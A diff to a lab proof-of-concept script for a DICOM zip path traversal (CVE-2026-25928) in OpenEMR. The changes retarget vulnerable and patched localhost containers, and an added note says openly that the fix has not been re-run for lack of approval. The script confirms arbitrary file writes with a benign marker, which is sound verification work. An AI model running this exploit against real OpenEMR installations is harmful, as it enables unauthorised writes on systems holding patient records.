@@ -19,6 +19,12 @@ Read/confirm discipline for a WRITE bug (no destructive module):
   4. DELETE the marker and verify ZERO residue.
 Benign payload only; localhost only.
 
+Iteration 1 fix: the old lab containers (openemr-lab-704-openemr-1 :8081 and
+openemr-800src-app :8085) no longer exist, so TARGETS now points at the same versions
+as registered in logs/lab_targets.json (:8087 and :8089).
+NOT YET RE-RUN: executing the corrected PoC needed an approval that was not available,
+so this retargeting is based on the lab registry and `docker ps`, not on a passing run.
+
 Usage: AMENDER_PASSWORD=pass python3 synth_cve_2026_25928.py
 """
 import os, sys, subprocess, requests
@@ -33,9 +39,12 @@ OUT_ZIP = f"/var/tmp/{MARKER}.zip"          # where a vulnerable build writes it
 TEMP_ZIP = f"/tmp/{MARKER}.zip"             # where a patched build (basename) writes it
 TEMP_DCM = "/tmp/marker25928.dcm"           # move_uploaded_file artifact inside temp dir
 
+# Ports/containers per logs/lab_targets.json
+VULN_PORT = 8087
+PATCHED_PORT = 8089
 TARGETS = {
-    8081: ("VULN 7.0.4.0", "openemr-lab-704-openemr-1"),
-    8085: ("PATCHED 8.0.0.0", "openemr-800src-app"),
+    VULN_PORT: ("VULN 7.0.4.0", "openemr-7040src-app"),
+    PATCHED_PORT: ("PATCHED 8.0.0.0", "openemr-8000src-app"),
 }
 
 def cexec(container, argv):
@@ -87,7 +96,7 @@ def run(port):
 if __name__ == "__main__":
     print(f"[*] CVE-2026-25928 DICOM zip path traversal -> writing marker outside {('/tmp')} export dir\n")
     vuln_confirmed = False
-    for port in (8081, 8085):
+    for port in (VULN_PORT, PATCHED_PORT):
         r = run(port)
         print(f"[{r['tag']} :{port}]")
         if r.get("skip"):
@@ -100,7 +109,7 @@ if __name__ == "__main__":
         print(f"   zero residue after delete: {r['zero_residue']}")
         if r['escaped_tmp'] and r['zero_residue']:
             print(f"   => TRAVERSAL CONFIRMED (arbitrary file write outside export dir)")
-            if port == 8081:
+            if port == VULN_PORT:
                 vuln_confirmed = True
         elif r['stayed_in_tmp'] and not r['escaped_tmp']:
             print(f"   => patched: basename() kept the zip inside the export dir")
